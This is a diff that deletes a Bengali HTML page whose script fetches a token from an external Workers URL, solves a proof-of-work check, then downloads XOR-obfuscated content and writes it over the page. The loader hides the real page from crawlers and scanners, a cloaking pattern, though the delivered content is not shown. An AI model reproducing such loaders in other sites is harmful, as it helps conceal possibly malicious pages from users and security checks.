@@ -1,12 +1,1 @@
-<!DOCTYPE html><html lang="bn"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta name="robots" content="noindex"><title>Loading…</title></head><body><noscript>JavaScript চালু করুন</noscript><script>
-var API='https://shop.topbd.workers.dev'; // ← আপনার Worker URL বসান (শেষে / দেবেন না)
-(async function(){try{
-var r=await fetch(API+'/n?p=index',{cache:'no-store'});if(!r.ok)throw 0;var j=await r.json();
-await new Promise(function(x){setTimeout(x,500)});
-var x=7,st=j.n+j.s,i,k2;for(i=0;i<2000;i++)for(k2=0;k2<st.length;k2++)x=(x*131+st.charCodeAt(k2)+i)%2147483629;
-var q=await fetch(API+'/p',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({n:j.n,t:j.t,pg:'index',g:j.g,p:String(x)}),cache:'no-store'});
-if(!q.ok)throw 0;var o=await q.json();
-var k=atob(o.k),d=atob(o.d),u=new Uint8Array(d.length),m;for(m=0;m<d.length;m++)u[m]=d.charCodeAt(m)^k.charCodeAt(m%k.length);
-var t=new TextDecoder('utf-8').decode(u);document.open();document.write(t);document.close();
-}catch(e){document.body.textContent='লোড করা যায়নি — পেজ রিফ্রেশ করুন'}})();
-</script></body></html>
+777
